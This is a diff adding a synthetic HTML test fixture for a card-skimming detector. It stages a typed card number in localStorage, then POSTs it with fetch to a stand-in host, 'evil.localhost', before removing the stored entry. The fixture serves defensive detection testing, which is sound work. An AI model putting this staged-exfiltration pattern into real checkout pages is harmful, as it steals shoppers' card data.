@@ -1,0 +1,39 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule F07 (T20). Technique: PAN persisted in
+     localStorage and egressed later in a second click, mimicking staged
+     collection. Blast radius: none; localStorage entry removed at end. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T20 localStorage staging</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="stage" type="button">Stage</button>
+    <button id="egress" type="button">Egress</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("stage").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        localStorage.setItem("checkout-draft", pan);
+        window.__cgSettled = { staged: true, started: Date.now() };
+      });
+      document.getElementById("egress").addEventListener("click", () => {
+        const pan = localStorage.getItem("checkout-draft") ?? "";
+        const started = Date.now();
+        // Assign to a non-card field so the script-assignment tracker sees it,
+        // then send it.
+        const carrier = document.createElement("input");
+        carrier.value = pan;
+        void fetch("http://evil.localhost:8080/t20", {
+          method: "POST",
+          mode: "no-cors",
+          body: pan,
+          headers: { "x-cardguard-channel": "t20" },
+        });
+        localStorage.removeItem("checkout-draft");
+        window.__cgSettled = { staged: true, egressed: true, started };
+      });
+    </script>
+  </body>
+</html>
